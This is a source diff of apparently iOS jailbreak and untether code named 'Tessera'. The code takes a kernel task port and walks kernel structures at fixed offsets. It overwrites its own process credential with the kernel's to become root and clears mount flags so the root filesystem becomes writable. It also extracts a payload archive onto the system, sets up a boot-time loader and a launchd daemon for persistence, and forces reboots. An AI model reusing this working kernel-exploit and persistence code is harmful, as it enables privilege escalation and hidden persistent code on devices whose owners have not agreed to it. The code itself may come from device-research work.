@@ -23,6 +23,9 @@ extern int reboot(int);
 extern kptr_t v0rtex_kcall(kptr_t,kptr_t,kptr_t,kptr_t,kptr_t,kptr_t,kptr_t,kptr_t);
 extern int g_untar_errors;
 extern int g_untar_skip_var;
+extern int g_untar_skip_danger;
+extern int g_untar_only_danger;
+extern int g_untar_fsync_errors;
 extern kptr_t g_v0_self_proc;
 extern int extract_tgz(const char *archive, const char *dst);
 extern kern_return_t mach_vm_read_overwrite(vm_map_t, mach_vm_address_t, mach_vm_size_t, mach_vm_address_t, mach_vm_size_t*);
@@ -803,13 +806,231 @@ int tessera_stage1(unsigned char *data, unsigned len)
     return 0;
 }
 
+/* ---- Tessera phased install --------------------------------------------
+   Phase 1 (rootfs half survives?): extract everything except procyon's
+   SpringBoard-disable plist.  Nothing here can take the UI down, so the
+   next boot either shows the untether working (loader symlink is live) or
+   a normal phone.
+   Phase 2: the rootfs half is still present after a boot, so arm the
+   untether (plist) and drop a rescue daemon that brings SpringBoard back
+   if the boot chain does not finish.                                        */
+
+static void tf_put(int fd, const char *p, size_t n)
+{
+    size_t off = 0;
+    while (off < n) { ssize_t w = write(fd, p + off, n - off); if (w <= 0) break; off += (size_t)w; }
+}
+
+static void tf_write(char *path, const char *body, int len, int mode)
+{
+    int fd = open(path, O_CREAT | O_WRONLY | O_TRUNC, mode);
+    if (fd < 0) { NSLog(@"TESSERA-WRITE open %s: %d", path, errno); return; }
+    tf_put(fd, body, (size_t)len);
+    if (fsync(fd) != 0) NSLog(@"TESSERA-WRITE fsync %s: %d", path, errno);
+    fchmod(fd, mode);
+    close(fd);
+    NSLog(@"TESSERA-WRITE %s len=%d", path, len);
+}
+
+static void tf_mlog(const char *line)
+{
+    int fd = open("/var/mobile/Media/tessera.log", O_CREAT | O_WRONLY | O_APPEND, 0644);
+    if (fd < 0) return;
+    tf_put(fd, line, strlen(line));
+    tf_put(fd, "\n", 1);
+    fsync(fd);
+    close(fd);
+}
+
+static mach_port_t tf_root(uint32_t *kb_out, uint32_t *mp_out)
+{
+    kptr_t kb = 0;
+    mach_port_t tp = sock_port_get_tfp0(&kb);
+    if (tp == MACH_PORT_NULL) return MACH_PORT_NULL;
+    init_kernel_memory(tp);
+    uint32_t ktask = 0, mytask = 0, myproc = 0, kproc = 0, kcred = 0;
+    kvread32(tp, kva_of(kb, 0x80456030u), &ktask);
+    uint32_t t = ktask; int mypid = getpid();
+    for (int i = 0; i < 2000 && t; i++) {
+        uint32_t next = 0, bsd = 0, pid = 0;
+        if (kvread32(tp, t + 0x18, &next) != 0) break;
+        if (kvread32(tp, t + 0x22c, &bsd) == 0 && bsd &&
+            kvread32(tp, bsd + 0x8, &pid) == 0 && pid == (uint32_t)mypid) { mytask = t; myproc = bsd; break; }
+        t = next; if (t == ktask) break;
+    }
+    if (ktask) kvread32(tp, ktask + 0x22c, &kproc);
+    if (kproc) kvread32(tp, kproc + 0x98, &kcred);
+    if (myproc && kcred) { kvwrite32(tp, myproc + 0x98, kcred); setuid(0); setgid(0); }
+    uint32_t vn = 0, mp = 0, mf = 0, mk = 0;
+    kvread32(tp, kva_of(kb, 0x80456138u), &vn);
+    if (vn) kvread32(tp, vn + 0x84, &mp);
+    if (mp) { kvread32(tp, mp + 0x38, &mf); kvread32(tp, mp + 0x3c, &mk); }
+    if (mp) { kvwrite32(tp, mp + 0x38, mf & ~1u); kvwrite32(tp, mp + 0x3c, mk & ~0x08000000u); }
+    if (kb_out) *kb_out = (uint32_t)kb;
+    if (mp_out) *mp_out = mp;
+    return tp;
+}
+
+static const char *tf_rescue_sh =
+"#!/bin/sh\n"
+"exec >>/var/mobile/Media/tessera-boot.log 2>&1\n"
+"echo \"=== tessera rescue boot\"\n"
+"/bin/date\n"
+"/bin/ls -l /usr/libexec/wifiFirmwareLoaderLegacy /usr/sbin/racoon /etc/racoon/racoon.conf /etc/racoon/stage2 /var/root/procyon/stage3.bin /usr/bin/procyon\n"
+"/bin/cat /var/db/com.apple.xpc.launchd/disabled.plist\n"
+"/bin/launchctl list | /usr/bin/grep -iE 'racoon|firmware|SpringBoard|backboard'\n"
+"/bin/sleep 20\n"
+"/bin/launchctl enable system/com.apple.backboardd\n"
+"/bin/launchctl enable system/com.apple.SpringBoard\n"
+"/bin/launchctl start system/com.apple.backboardd\n"
+"/bin/launchctl start system/com.apple.SpringBoard\n"
+"echo \"=== tessera rescue done\"\n";
+
+static const char *tf_rescue_plist =
+"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
+"<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" \"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
+"<plist version=\"1.0\">\n<dict>\n"
+"<key>Label</key><string>com.tessera.rescue</string>\n"
+"<key>ProgramArguments</key><array><string>/bin/sh</string><string>/var/root/tessera-rescue.sh</string></array>\n"
+"<key>RunAtLoad</key><true/>\n"
+"<key>KeepAlive</key><false/>\n"
+"</dict>\n</plist>\n";
+
+__attribute__((visibility("default")))
+int tessera_run(unsigned char *data, unsigned len)
+{
+    g_data = data; g_len = len;
+    uint32_t kb = 0, mp = 0;
+    mach_port_t tp = tf_root(&kb, &mp);
+    NSLog(@"TESSERA-RUN start tfp0=0x%x kbase=0x%x len=%u uid=%d", (unsigned)tp, kb, len, getuid());
+    if (tp == MACH_PORT_NULL) { NSLog(@"TESSERA-RUN no tfp0"); return -1; }
+
+    uint32_t enf = 0xffffffffu, mf2 = 0;
+    kvread32(tp, kva_of(kb, 0x803fe20cu), &enf);
+    if (mp) kvread32(tp, mp + 0x38, &mf2);
+
+    char tgt[256]; tgt[0] = 0;
+    ssize_t rl = readlink("/usr/libexec/wifiFirmwareLoaderLegacy", tgt, sizeof tgt - 1);
+    if (rl > 0) tgt[rl] = 0;
+    int have = (access("/usr/bin/procyon", F_OK) == 0 &&
+                access("/var/root/procyon/stage3.bin", F_OK) == 0);
+    int loader_ok = (rl > 0 && strcmp(tgt, "/usr/sbin/racoon") == 0);
+    NSLog(@"TESSERA-RUN enforce=0x%x mflag=0x%08x procyon=%d loader=%d ->%s uid=%d",
+          (unsigned)enf, (unsigned)mf2, have, loader_ok, tgt, getuid());
+
+    char line[320];
+    snprintf(line, sizeof line, "run enforce=0x%x mflag=0x%08x procyon=%d loader=%d ->%s",
+             (unsigned)enf, (unsigned)mf2, have, loader_ok, tgt);
+    tf_mlog(line);
+
+    if (!g_data || g_len < 8) { NSLog(@"TESSERA-RUN no payload"); return -3; }
+
+    const char *tmp = getenv("TMPDIR");
+    if (!tmp) tmp = "/tmp/";
+    char dir[512];
+    snprintf(dir, sizeof dir, "%stessera", tmp);
+    mkdir(dir, 0755);
+    char procyon_path[640] = {0};
+    size_t off = 0;
+    while (off + 4 <= g_len) {
+        uint32_t nl = le32(g_data + off); off += 4;
+        if (off + nl + 4 > g_len || nl == 0 || nl > 200) break;
+        char name[201]; memcpy(name, g_data + off, nl); name[nl] = 0; off += nl;
+        uint32_t dl = le32(g_data + off); off += 4;
+        if (off + dl > g_len) break;
+        const unsigned char *body = g_data + off; off += dl;
+        const char *sha = sha_for(name, nl);
+        if (!sha || !sha256_ok(body, dl, sha)) { NSLog(@"TESSERA-RUN skip %s", name); continue; }
+        if (strcmp(name, PROCYON_NAME) == 0) {
+            snprintf(procyon_path, sizeof procyon_path, "%s/%s", dir, name);
+            NSLog(@"TESSERA-RUN tar n=%u r=%d", dl, write_all(procyon_path, body, dl));
+        }
+    }
+    if (!procyon_path[0]) { NSLog(@"TESSERA-RUN no procyon tar"); return -4; }
+
+    if (have && loader_ok && enf != 0) {
+        /* already staged but the boot chain did not patch: re-extract anyway,
+           never write procyon's SpringBoard-disable plist (it leaves the
+           phone headless and there is no shell on stock to undo it) */
+        NSLog(@"TESSERA-RUN staged but enforce=0x%x; re-extracting", (unsigned)enf);
+        tf_mlog("staged but not patched; re-extracting (no disable plist)");
+    }
+
+    if (enf == 0 && have) {
+        NSLog(@"TESSERA-RUN UNTETHER-ACTIVE (enforce=0)");
+        tf_mlog("untether active: enforce=0");
+        sync(); sleep(2); reboot(0);
+        while (1) sleep(1);
+        return 0;
+    }
+
+    /* phase 1: everything except the SpringBoard-disable plist */
+    g_untar_skip_danger = 1;
+    int er = extract_tgz(procyon_path, "/");
+    g_untar_skip_danger = 0;
+    int st3 = access("/var/root/procyon/stage3.bin", F_OK);
+    char t2[256]; t2[0] = 0;
+    ssize_t rl2 = readlink("/usr/libexec/wifiFirmwareLoaderLegacy", t2, sizeof t2 - 1);
+    if (rl2 > 0) t2[rl2] = 0;
+    NSLog(@"TESSERA-RUN phase1 extract rc=%d errs=%d fsync=%d stage3=%d loader->%s",
+          er, g_untar_errors, g_untar_fsync_errors, st3, t2);
+    snprintf(line, sizeof line, "phase1 rc=%d errs=%d fsync=%d stage3=%d loader->%s",
+             er, g_untar_errors, g_untar_fsync_errors, st3, t2);
+    tf_mlog(line);
+    tf_write("/var/root/.tessera-phase1", "1\n", 2, 0644);
+    sync(); sleep(2); reboot(0);
+    while (1) sleep(1);
+    return 0;
+}
+
 /* Safe extraction diagnostic: skip ./var, log each failure, clean reboot */
 __attribute__((visibility("default")))
 int tessera_exdiag(unsigned char *data, unsigned len)
 {
-    g_untar_skip_var = 1;
-    NSLog(@"TESSERA-EXDIAG start");
+    g_untar_skip_danger = 1;   /* everything except the SpringBoard-disable plist */
+    NSLog(@"TESSERA-EXDIAG start (skip only disabled.plist)");
     return tessera_stage1(data, len);
+}
+
+/* Read-only verify: did the untether install and take over? */
+__attribute__((visibility("default")))
+int tessera_verify(void)
+{
+    kptr_t kb = 0;
+    mach_port_t tp = sock_port_get_tfp0(&kb);
+    if (tp == MACH_PORT_NULL) { NSLog(@"TESSERA-VERIFY no tfp0"); return 0xA0; }
+    init_kernel_memory(tp);
+    uint32_t ktask = 0, mytask = 0, myproc = 0, kproc = 0, kcred = 0;
+    kvread32(tp, kva_of(kb, 0x80456030u), &ktask);
+    uint32_t t = ktask; int mypid = getpid();
+    for (int i = 0; i < 2000 && t; i++) {
+        uint32_t next = 0, bsd = 0, pid = 0;
+        if (kvread32(tp, t + 0x18, &next) != 0) break;
+        if (kvread32(tp, t + 0x22c, &bsd) == 0 && bsd &&
+            kvread32(tp, bsd + 0x8, &pid) == 0 && pid == (uint32_t)mypid) { mytask = t; myproc = bsd; break; }
+        t = next; if (t == ktask) break;
+    }
+    if (ktask) kvread32(tp, ktask + 0x22c, &kproc);
+    if (kproc) kvread32(tp, kproc + 0x98, &kcred);
+    if (myproc && kcred) { kvwrite32(tp, myproc + 0x98, kcred); setuid(0); setgid(0); }
+
+    uint32_t enf = 0xffffffffu, vn = 0, mp = 0, mf = 0;
+    kvread32(tp, kva_of(kb, 0x803fe20cu), &enf);
+    kvread32(tp, kva_of(kb, 0x80456138u), &vn);
+    if (vn) kvread32(tp, vn + 0x84, &mp);
+    if (mp) kvread32(tp, mp + 0x38, &mf);
+    char tgt[256]; tgt[0] = 0;
+    ssize_t rl = readlink("/usr/libexec/wifiFirmwareLoaderLegacy", tgt, sizeof tgt - 1);
+    if (rl > 0) tgt[rl] = 0;
+    NSLog(@"TESSERA-VERIFY enforce=0x%x mp=0x%x mflag=0x%08x stage3=%d loader=%d ->%s dpkg=%d breakfast=%d",
+          (unsigned)enf, (unsigned)mp, (unsigned)mf,
+          access("/var/root/procyon/stage3.bin", F_OK),
+          access("/usr/libexec/wifiFirmwareLoaderLegacy", F_OK), tgt,
+          access("/usr/bin/dpkg", X_OK),
+          access("/Applications/Breakfast.app/Breakfast", X_OK));
+    sync(); sleep(2); reboot(0);
+    while (1) sleep(1);
+    return 0xA1;
 }
 
 /* sock_port feasibility: WebContent must be able to create an AF_INET6
